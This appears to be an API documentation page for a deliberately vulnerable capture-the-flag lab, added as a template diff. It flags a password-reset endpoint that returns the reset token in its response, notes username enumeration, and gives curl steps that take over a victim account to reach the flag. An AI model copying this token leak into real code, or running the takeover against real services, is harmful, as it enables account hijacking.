@@ -1,0 +1,133 @@
+{% extends "base.html" %}
+{% block content %}
+<div class="container">
+
+  <nav>
+    <a href="/">Lab</a>
+    <a href="/docs" class="active">API Docs</a>
+  </nav>
+
+  <div class="hero">
+    <h1>API Reference</h1>
+    <p class="sub">All endpoints on port 5021. Send JSON bodies with <code>Content-Type: application/json</code>.</p>
+  </div>
+
+  <!-- auth endpoints -->
+  <div class="card">
+    <h2>Authentication Endpoints</h2>
+    <table>
+      <thead>
+        <tr><th>Method</th><th>Path</th><th>Description</th></tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td><span class="method">POST</span></td>
+          <td><code>/api/auth/register</code></td>
+          <td>Create a new account</td>
+        </tr>
+        <tr>
+          <td><span class="method">POST</span></td>
+          <td><code>/api/auth/login</code></td>
+          <td>Log in, receive session token</td>
+        </tr>
+        <tr>
+          <td><span class="method">POST</span></td>
+          <td><code>/api/auth/request-password-reset</code></td>
+          <td><span class="highlight">🐛 VULNERABLE</span> — returns reset token in response</td>
+        </tr>
+        <tr>
+          <td><span class="method">POST</span></td>
+          <td><code>/api/auth/reset-password</code></td>
+          <td>Consume token, set new password, receive session</td>
+        </tr>
+        <tr>
+          <td><span class="method">GET</span></td>
+          <td><code>/api/auth/me</code></td>
+          <td>Authenticated user info (flag appears here when logged in as victim)</td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <!-- register -->
+  <div class="card">
+    <h2>POST /api/auth/register</h2>
+    <pre>curl -X POST http://localhost:5021/api/auth/register \
+  -H "Content-Type: application/json" \
+  -d '{"email": "you@example.com", "username": "you", "password": "pass123"}'</pre>
+    <p style="font-size:0.875rem; color:var(--muted);">Returns <code>201</code> on success, <code>409</code> if email already exists.</p>
+  </div>
+
+  <!-- login -->
+  <div class="card">
+    <h2>POST /api/auth/login</h2>
+    <pre>curl -X POST http://localhost:5021/api/auth/login \
+  -H "Content-Type: application/json" \
+  -d '{"email": "attacker@acmecorp.lab", "password": "hack123"}'</pre>
+    <p style="font-size:0.875rem; color:var(--muted);">Returns <code>{"session_token": "...", "username": "..."}</code>.</p>
+  </div>
+
+  <!-- request-password-reset (THE BUG) -->
+  <div class="card">
+    <h2>POST /api/auth/request-password-reset &nbsp;<span class="vuln">VULNERABLE</span></h2>
+    <pre>curl -X POST http://localhost:5021/api/auth/request-password-reset \
+  -H "Content-Type: application/json" \
+  -d '{"email": "victim@acmecorp.lab"}'</pre>
+    <p style="font-size:0.875rem; margin-bottom:0.5rem;"><strong>Vulnerable response (registered email):</strong></p>
+    <pre>{
+  "message":    "If that email is registered, a reset link has been sent.",
+  "reset_token": "xK9mP2vQrL8nWjT5yH3bC..."
+}</pre>
+    <p style="font-size:0.875rem; margin-bottom:0.5rem;"><strong>Response for unregistered email:</strong></p>
+    <pre>{
+  "message": "If that email is registered, a reset link has been sent."
+}</pre>
+    <p style="font-size:0.875rem; color:var(--muted);">
+      <span class="note">Note</span> &nbsp;
+      Absence of the <code>reset_token</code> field for unregistered emails enables username enumeration
+      as a secondary finding.
+    </p>
+  </div>
+
+  <!-- reset-password -->
+  <div class="card">
+    <h2>POST /api/auth/reset-password</h2>
+    <pre>curl -X POST http://localhost:5021/api/auth/reset-password \
+  -H "Content-Type: application/json" \
+  -d '{
+    "email":        "victim@acmecorp.lab",
+    "token":        "&lt;token from previous step&gt;",
+    "new_password": "pwned123"
+  }'</pre>
+    <p style="font-size:0.875rem; color:var(--muted);">Returns <code>{"session_token": "...", "username": "alice"}</code> on success. Token is single-use.</p>
+  </div>
+
+  <!-- me -->
+  <div class="card">
+    <h2>GET /api/auth/me</h2>
+    <pre>curl http://localhost:5021/api/auth/me \
+  -H "Authorization: Bearer &lt;session_token&gt;"</pre>
+    <p style="font-size:0.875rem; color:var(--muted);">
+      Returns the authenticated user's profile. The <code>flag</code> field is included
+      only when logged in as <code>victim@acmecorp.lab</code>.
+    </p>
+    <p style="font-size:0.875rem; margin-top:0.75rem;"><strong>Example response (as victim):</strong></p>
+    <pre>{
+  "id":         2,
+  "email":      "victim@acmecorp.lab",
+  "username":   "alice",
+  "role":       "user",
+  "created_at": "2026-09-01",
+  "flag":       "FLAG{...}"
+}</pre>
+  </div>
+
+  <!-- attacker token -->
+  <div class="card">
+    <h2>Pre-Seeded Attacker Session</h2>
+    <pre>Authorization: Bearer attacker-session-aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa</pre>
+    <p style="font-size:0.875rem; color:var(--muted);">Use this to verify you can call <code>/api/auth/me</code> as the attacker before attempting the exploit.</p>
+  </div>
+
+</div>
+{% endblock %}
